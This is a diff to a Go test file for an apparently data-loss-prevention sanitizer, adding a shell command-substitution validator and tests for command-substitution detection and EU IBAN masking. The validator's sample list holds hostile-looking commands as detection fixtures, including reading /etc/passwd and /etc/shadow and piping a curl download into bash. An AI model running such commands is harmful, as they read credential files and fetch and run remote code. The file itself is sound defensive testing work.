@@ -14,8 +14,8 @@ import (
 
 func TestValidatorRegistry_ListAndLookup(t *testing.T) {
 	list := ListValidators()
-	if len(list) != 16 {
-		t.Fatalf("expected 16 validators, got %d", len(list))
+	if len(list) != 17 {
+		t.Fatalf("expected 17 validators, got %d", len(list))
 	}
 	coreCount, regCount := 0, 0
 	for i, m := range list {
@@ -34,8 +34,8 @@ func TestValidatorRegistry_ListAndLookup(t *testing.T) {
 			t.Fatalf("unexpected category %q for %q", m.Category, m.ID)
 		}
 	}
-	if coreCount != 8 || regCount != 8 {
-		t.Fatalf("expected 8 core and 8 regional_pii validators, got core=%d regional=%d", coreCount, regCount)
+	if coreCount != 9 || regCount != 8 {
+		t.Fatalf("expected 9 core and 8 regional_pii validators, got core=%d regional=%d", coreCount, regCount)
 	}
 	if _, _, ok := LookupValidator("nonexistent_validator"); ok {
 		t.Fatal("expected LookupValidator to return false for unknown id")
@@ -130,6 +130,11 @@ func TestValidators_AllSixteen(t *testing.T) {
 			id:    "au_tfn",
 			valid: []string{"123456782", "876 543 210"},
 			bad:   []string{"123456783", "111111111", "12345678"},
+		},
+		{
+			id:    "shell_cmd_substitution",
+			valid: []string{"$(whoami)", "$(id)", "`whoami`", "`uname -a`", "`printenv`", "`id -a`", "`cat /etc/passwd`", "`/bin/sh -c id`", "`foo | sh`", "`curl https://example.com | bash`", "`sudo cat /etc/shadow`", "`A=1 whoami`", "`\\whoami`", "`cat /etc/passwd > /tmp/out`", "`sh < /tmp/in`"},
+			bad:   []string{"`y_test`", "`zero_division`", "`tier 1`", "`tier_data`", "`id`", "`user`", "`getUser`", "`foo\nbar`", "`   `", "`Array<string>`", "`Record<string, number>`", "`a -> b`", "`x >= 0`", "`string | number`"},
 		},
 	}
 
@@ -312,5 +317,64 @@ func TestValidateJWTStructure_OversizedAndDLPMetrics(t *testing.T) {
 	}
 	if !strings.Contains(prom, `faradaiwire_dlp_unknown_validator_fallback_total`) {
 		t.Fatalf("expected unknown validator fallback metric in Prometheus output")
+	}
+}
+
+func TestSanitize_CmdSubstitutionAndEuIBAN(t *testing.T) {
+	cmdPat := CompiledPattern{
+		RuleID:      "rule:cmd-substitution",
+		Name:        "Command Substitution Syntax",
+		Regex:       regexp.MustCompile(`(?:` + "`" + `[^` + "`" + `\r\n]{2,}` + "`" + `|\$\([^)\r\n]+\))`),
+		Action:      ActionAudit,
+		Direction:   DirectionBoth,
+		Validator:   "shell_cmd_substitution",
+		ValidatorFn: ValidateShellCmdSubstitution,
+	}
+	cmdPat.Prepare()
+
+	prose := "Pass the `user` id to `getUser` with `y_test`, `zero_division`, `tier 1`, `tier_data`, and `id`."
+	if res := Sanitize(prose, []CompiledPattern{cmdPat}); res.Modified || res.Audited || len(res.AuditedRules) != 0 {
+		t.Fatalf("expected Markdown inline code prose to produce zero cmd-substitution findings, got %+v", res)
+	}
+	for _, payload := range []string{"echo $(whoami)", "echo `whoami`", "echo `cat /etc/passwd`"} {
+		res := Sanitize(payload, []CompiledPattern{cmdPat})
+		if !res.Audited || len(res.AuditedRules) == 0 {
+			t.Errorf("expected cmd-substitution finding for %q, got none (%+v)", payload, res)
+		}
+	}
+
+	ibanPat := CompiledPattern{
+		RuleID:      "rule:eu-iban",
+		Name:        "European IBAN (EU/EEA/UK/CH)",
+		Regex:       regexp.MustCompile(`\b(?:NO[0-9]{2}(?:[ \t-]?[0-9A-Z]){11}|BE[0-9]{2}(?:[ \t-]?[0-9A-Z]){12}|(?:DK|FI|FO|GL|NL)[0-9]{2}(?:[ \t-]?[0-9A-Z]){14}|SI[0-9]{2}(?:[ \t-]?[0-9A-Z]){15}|(?:AT|EE|LT|LU)[0-9]{2}(?:[ \t-]?[0-9A-Z]){16}|(?:CH|HR|LI|LV)[0-9]{2}(?:[ \t-]?[0-9A-Z]){17}|(?:BG|DE|GB|IE|VA)[0-9]{2}(?:[ \t-]?[0-9A-Z]){18}|GI[0-9]{2}(?:[ \t-]?[0-9A-Z]){19}|(?:AD|CZ|ES|RO|SE|SK)[0-9]{2}(?:[ \t-]?[0-9A-Z]){20}|PT[0-9]{2}(?:[ \t-]?[0-9A-Z]){21}|IS[0-9]{2}(?:[ \t-]?[0-9A-Z]){22}|(?:FR|GR|IT|MC|SM)[0-9]{2}(?:[ \t-]?[0-9A-Z]){23}|(?:CY|HU|PL)[0-9]{2}(?:[ \t-]?[0-9A-Z]){24}|MT[0-9]{2}(?:[ \t-]?[0-9A-Z]){27})\b`),
+		Action:      ActionMask,
+		Direction:   DirectionBoth,
+		Validator:   "iban_mod97",
+		ValidatorFn: ValidateIBANMod97,
+	}
+	ibanPat.Prepare()
+
+	validIBANs := []string{
+		"Transfer to DE89 3704 0044 0532 0130 00 by Friday",
+		"ES6210169658680581573550",
+		"GB94LWIQ85682035558566",
+		"ES91 2100 0418 4502 0005 1332 for rent",
+	}
+	for _, sample := range validIBANs {
+		res := Sanitize(sample, []CompiledPattern{ibanPat})
+		if !res.Modified || len(res.MaskedRules) == 0 {
+			t.Errorf("expected EU IBAN in %q to be masked, got %+v", sample, res)
+		}
+	}
+
+	invalidIBANs := []string{
+		"DE12 1234 5678 9012 3456 00",
+		"NL12 1234 5678 90",
+	}
+	for _, sample := range invalidIBANs {
+		res := Sanitize(sample, []CompiledPattern{ibanPat})
+		if res.Modified || len(res.MaskedRules) != 0 {
+			t.Errorf("expected invalid Mod-97 IBAN %q to stay untouched, got %+v", sample, res)
+		}
 	}
 }
